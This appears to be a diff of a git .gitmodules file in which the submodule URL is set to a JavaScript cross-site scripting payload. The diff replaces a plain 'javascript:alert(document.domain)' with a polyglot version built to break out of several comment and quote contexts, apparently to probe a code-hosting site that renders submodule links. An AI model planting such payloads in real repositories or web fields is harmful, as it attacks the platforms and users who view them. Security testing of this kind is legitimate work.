@@ -1,3 +1,3 @@
 [submodule "sysyruntimelibrary"]
 	path = sysyruntimelibrary
-	url = javascript:alert(document.domain)
+	url = javascript:/*-/*//*\/'/*"/**/(alert(document.domain))//`
